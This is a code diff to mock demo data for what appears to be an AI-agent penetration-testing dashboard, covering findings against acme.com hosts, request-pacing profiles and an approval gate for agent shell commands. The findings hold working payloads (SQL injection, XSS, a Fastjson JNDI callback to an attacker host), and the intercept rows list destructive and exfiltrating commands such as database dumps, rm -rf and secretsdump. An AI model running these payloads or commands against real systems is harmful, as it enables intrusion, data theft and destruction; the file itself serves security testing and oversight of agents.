@@ -30,6 +30,9 @@ import type {
   MCPServer,
   MCPTool,
   MissingSkill,
+  NoiseProfile,
+  NoiseProfileLimits,
+  NoiseSnapshot,
   PromptVar,
   PromptVersion,
   SessionTokenUsage,
@@ -600,6 +603,7 @@ export const findings: Finding[] = [
     name: "Error-based SQL injection in the website search endpoint",
     severity: "high",
     status: "pending",
+    report_state: "submitted",
     report:
       '## Overview\n\nThe `q` parameter of `www.acme.com/search` has an **error-based SQL injection** (MSSQL), allowing the database version, schema, and even sensitive data to be read.\n\n## Impact\n\n- The schema and user/order data of the `acme_prod` database can be read\n- Error echoing makes exploitation quick to build, so the risk is high\n\n## Reproduction\n\n1. Trigger the error-based injection:\n\n```\nGET /search?q=1\' AND 1=CONVERT(int,@@version)--\n```\n\n2. The response echoes an MSSQL version error, confirming the injection\n3. Enumerate the databases further: `sqlmap -u "https://www.acme.com/search?q=1" --dbs`\n\n## Remediation\n\n- Switch everything to parameterized/prepared statements and eliminate string concatenation\n- Disable detailed error echoing in production\n- Give the database account least privilege and disable dangerous extensions like `xp_cmdshell`\n',
     summary: "Error-based SQL injection in the q parameter of www.acme.com/search",
@@ -616,6 +620,7 @@ export const findings: Finding[] = [
     vulnclass: "IDOR",
     severity: "high",
     status: "pending",
+    report_state: "accepted",
     summary: "api.acme.com/v1/orders?id= allows reading other users' orders (broken access control)",
     evidence:
       "Changing id=1001 to id=1002 returns another user's order (including shipping address and phone number), with no ownership check.",
@@ -642,6 +647,7 @@ export const findings: Finding[] = [
     vulnclass: "Reflected XSS",
     severity: "medium",
     status: "pending",
+    report_state: "duplicate",
     summary: "The search page does not escape the q parameter, allowing reflected XSS",
     evidence: "q=<script>alert(document.domain)</script> is echoed verbatim in the result title.",
     task_id: "t-acme-web",
@@ -680,6 +686,7 @@ export const findings: Finding[] = [
     vulnclass: "Open Redirect",
     severity: "low",
     status: "pending",
+    report_state: "rejected",
     summary: "Arbitrary redirect via the next parameter after login",
     evidence: "/login?next=https://evil.example redirects (302) to an external site after login.",
     task_id: "t-acme-web",
@@ -743,6 +750,7 @@ export const findings: Finding[] = [
     name: "Fastjson deserialization RCE in the shop storefront",
     severity: "critical",
     status: "confirmed",
+    report_state: "submitted",
     report:
       '## Overview\n\nThe `/api/import` endpoint of `shop.acme.com` uses **Fastjson 1.2.24** to parse user-controlled JSON with `safeMode` disabled, allowing an arbitrary class to be specified via `@type` to trigger **JNDI injection → remote command execution**.\n\n## Impact\n\n- An unauthenticated attacker can run arbitrary commands on the DMZ web server (`www-data@dmz-web01`)\n- Combined with later privilege escalation, it becomes a pivot into the internal network\n\n## Reproduction\n\n1. Build a JNDI payload:\n\n```json\n{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://attacker/Exploit","autoCommit":true}\n```\n\n2. `POST /api/import` with `Content-Type: application/json`\n3. The target calls back to dnslog and lands a reverse shell\n\n## Remediation\n\n- Upgrade Fastjson to **1.2.83+** and enable `safeMode`\n- Add authentication and origin validation to `/api/import`\n- Egress restrictions: forbid business servers from initiating outbound LDAP/RMI connections\n',
     summary: "Fastjson 1.2.24 deserialization RCE on shop.acme.com",
@@ -3435,6 +3443,7 @@ export const tools: Tool[] = [
 export const settings: Settings = {
   traffic_capture: true,
   agent_traffic_binding: false,
+  noise_profile: "balanced",
   llm_record: false,
   web_search_enabled: true,
   web_search_backend: "ddgs",
@@ -3450,6 +3459,26 @@ export const settings: Settings = {
   update_repo: "feelmypain/sentry",
   default_update_repo: "feelmypain/sentry",
 };
+
+const NOISE_LIMITS: Record<NoiseProfile, NoiseProfileLimits> = {
+  off: { rps_per_host: 0, burst_per_host: 0, max_in_flight_per_host: 0, max_in_flight_global: 0, jitter_min_ms: 0, jitter_max_ms: 0 },
+  quiet: { rps_per_host: 0.5, burst_per_host: 2, max_in_flight_per_host: 1, max_in_flight_global: 4, jitter_min_ms: 400, jitter_max_ms: 1200 },
+  balanced: { rps_per_host: 3, burst_per_host: 6, max_in_flight_per_host: 3, max_in_flight_global: 12, jitter_min_ms: 80, jitter_max_ms: 250 },
+  aggressive: { rps_per_host: 15, burst_per_host: 20, max_in_flight_per_host: 8, max_in_flight_global: 32, jitter_min_ms: 10, jitter_max_ms: 40 },
+};
+
+export function mockNoiseSnapshot(profile: NoiseProfile = "balanced"): NoiseSnapshot {
+  return {
+    profile,
+    limits: NOISE_LIMITS[profile] ?? NOISE_LIMITS.balanced,
+    user_agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.0.0.0 Safari/537.36",
+    hosts: [
+      { host: "www.acme.com", requests: 142, paced: 28, cache_hits: 19, backoffs: 1, in_flight: 1 },
+      { host: "api.acme.com", requests: 89, paced: 14, cache_hits: 6, backoffs: 2, in_flight: 0 },
+      { host: "shop.acme.com", requests: 47, paced: 5, cache_hits: 3, backoffs: 0, in_flight: 0 },
+    ],
+  };
+}
 
 // ── LLM failover (failover) ──────────────────────────────────────────────────
 // demo: the active profile is healthy; the backup profile just tripped the circuit breaker due to insufficient balance and is cooling down.
@@ -3533,6 +3562,8 @@ export const interceptPending: InterceptPending[] = [
     tool_name: "bash",
     tool_input: { command: "mysqldump -h 203.0.113.10 -uroot acme_prod > /tmp/dump.sql" },
     status: "pending",
+    risk_level: "high",
+    suggested_argv_prefix: "mysqldump -h",
     reason: "Data exfiltration gate: a full-database export requires manual approval",
     created_at: T("2026-07-26T03:58:00Z"),
   },
@@ -3547,6 +3578,7 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "dd if=/dev/zero of=/tmp/x" },
     status: "denied",
+    risk_level: "high",
     reason: "Destructive commands require approval",
     created_at: T("2026-07-25T20:00:00Z"),
     decided_at: T("2026-07-25T20:01:00Z"),
@@ -3561,6 +3593,7 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "rm -rf /var/www/html" },
     status: "denied",
+    risk_level: "high",
     reason: "[模型] Deleting the target's production file (D4)",
     created_at: T("2026-07-25T18:00:00Z"),
     decided_at: T("2026-07-25T18:00:05Z"),
@@ -3576,6 +3609,7 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc" },
     status: "allowed",
+    risk_level: "high",
     reason: "Outbound traffic denied outright",
     created_at: T("2026-07-26T00:05:00Z"),
     decided_at: T("2026-07-26T00:06:00Z"),
@@ -3590,8 +3624,40 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: 'mysql -e "DROP TABLE users_bak_0921"' },
     status: "pending",
+    risk_level: "high",
+    suggested_argv_prefix: "mysql -e",
     reason: "[模型] Suspected backup table; cannot determine whether it is production data",
     created_at: T("2026-07-25T15:14:00Z"),
+    conv_title: "",
+    conv_agent_key: "",
+    rule_name: "",
+  },
+  {
+    id: 95,
+    task_id: "t-acme-web",
+    agent_name: "work#4",
+    tool_name: "Bash",
+    tool_input: { command: "nmap -sV -p 80,443,8080 203.0.113.10" },
+    status: "pending",
+    risk_level: "medium",
+    suggested_argv_prefix: "nmap -sV",
+    reason: "Active service version probe on target host",
+    created_at: T("2026-07-26T03:56:00Z"),
+    conv_title: "",
+    conv_agent_key: "",
+    rule_name: "",
+  },
+  {
+    id: 96,
+    task_id: "t-acme-api",
+    agent_name: "work#2",
+    tool_name: "Bash",
+    tool_input: { command: "curl -sI https://api.acme.com/v1/health" },
+    status: "pending",
+    risk_level: "low",
+    suggested_argv_prefix: "curl -sI",
+    reason: "Read-only header check",
+    created_at: T("2026-07-26T03:59:00Z"),
     conv_title: "",
     conv_agent_key: "",
     rule_name: "",
